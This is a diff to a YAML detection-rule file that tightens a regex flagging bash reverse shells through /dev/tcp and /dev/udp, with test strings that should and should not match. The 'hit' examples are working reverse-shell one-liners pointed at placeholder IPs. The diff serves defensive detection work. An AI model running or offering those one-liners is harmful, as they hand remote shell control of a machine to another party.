@@ -308,12 +308,24 @@ patterns:
   - id: b-rev-devtcp
     action: review
     category: revshell
-    desc: bash 直连 /dev/tcp 或 /dev/udp
-    pattern: '/dev/(tcp|udp)/'
+    desc: 交互 shell 或 shell 自身的标准流接到 /dev/tcp、/dev/udp 套接字
+    pattern: '/dev/(?:tcp|udp)/\S+[^|\n]{0,160}(?:^|[|;&(\s"''`])(?:\S*/)?(?:ba|da|z|k|tc|a)?sh\s+(?:-{1,2}\S+\s+)*-i\b|(?:^|[|;&(\s"''`])(?:\S*/)?(?:ba|da|z|k|tc|a)?sh\s+(?:-{1,2}\S+\s+)*-i\b[^|\n]{0,160}/dev/(?:tcp|udp)/|\bexec\s+(?:2)?(?:&>|>>?)\s*&?\s*/dev/(?:tcp|udp)/|(?:>|<)&\s*\d+\s+(?:>|<)&\s*\d+\s+2(?:>|<)&\s*\d+\b|(?:&?>|>>?|>&)\s*/dev/(?:tcp|udp)/\S+\s+0?(?:>|<)&\s*[12]\b'
     hit:
       - 'bash -i >& /dev/tcp/203.0.113.10/4444 0>&1'
-      - 'exec 3<>/dev/udp/10.0.0.9/53'
+      - '/bin/bash -i >& /dev/tcp/203.0.113.10/4444 0>&1'
+      - 'exec >& /dev/tcp/203.0.113.10/4444'
+      - 'exec > /dev/tcp/203.0.113.10/4444'
+      - 'bash >& /dev/tcp/203.0.113.10/4444 0>&1'
+      - 'sh > /dev/tcp/203.0.113.10/4444 0<&1'
+      - '0<&196;exec 196<>/dev/tcp/203.0.113.10/4444; sh <&196 >&196 2>&196'
+      - 'bash -c "bash -i >& /dev/tcp/203.0.113.10/4444 0>&1"'
     miss:
+      - 'timeout 8 bash -c ''exec 3<>/dev/tcp/10.0.188.65/23; head -c 400 <&3'' | cat -v'
+      - 'exec 3<>/dev/udp/10.0.0.9/53'
+      - 'echo -e "GET / HTTP/1.0\r\n\r\n" > /dev/tcp/10.0.0.5/80'
+      - 'cat < /dev/tcp/10.0.0.5/8080'
+      - 'timeout 2 bash -c ''</dev/tcp/10.0.0.5/22'' && echo open'
+      - '(echo > /dev/tcp/10.0.0.5/22) >/dev/null 2>&1 && echo up'
       - 'curl http://203.0.113.10/'
       - 'nmap -p 4444 203.0.113.10'
 
